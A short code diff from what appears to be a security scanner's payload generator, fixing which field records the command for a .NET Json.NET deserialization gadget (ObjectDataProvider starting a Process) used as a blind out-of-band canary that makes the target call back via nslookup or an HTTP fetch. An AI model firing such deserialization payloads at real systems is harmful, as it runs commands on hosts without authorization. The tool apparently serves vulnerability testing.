@@ -1679,7 +1679,10 @@ class PayloadMutation:
             '"ObjectInstance":{"$type":"System.Diagnostics.Process, System"}}'
         )
         b64 = base64.b64encode(raw.encode()).decode()
-        payload = self._make_payload("dotnet_jsonnet_oob", f"ObjectDataProvider: {kind} callback", url, b64)
+        # `command` (not `url`) — 2026-12-02: passing url made the nslookup variant report
+        # command="http://<token>…/" (extension showed "fetch http://…") while it actually runs
+        # `nslookup <token>…`. Same field the ysonet branch fills (_mutate_dotnet_oob).
+        payload = self._make_payload("dotnet_jsonnet_oob", f"ObjectDataProvider: {kind} callback", command, b64)
         payload["payload_raw"] = raw
         payload["note"] = (
             f"Blind OOB canary — if TypeNameHandling.All deserializes this, the target fetches {url}; "
